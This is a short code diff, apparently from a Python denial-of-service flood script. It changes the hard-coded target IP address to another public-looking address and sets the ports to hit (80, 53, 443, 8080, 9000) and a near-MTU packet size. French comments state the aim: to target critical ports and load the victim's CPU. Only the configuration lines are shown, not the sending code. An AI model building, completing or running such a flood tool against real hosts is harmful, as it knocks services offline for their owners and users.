@@ -3,7 +3,7 @@ import threading
 import time
 import random
 
-TARGET_IP = "90.126.78.54"
+TARGET_IP = "83.192.29.115"
 # On cible plusieurs ports critiques : Web(80), DNS(53), et un port aléatoire élevé
 PORTS = [80, 53, 443, 8080, 9000] 
 PACKET_SIZE = 1400 # Paquets presque à la taille max (MTU) pour charger le CPU
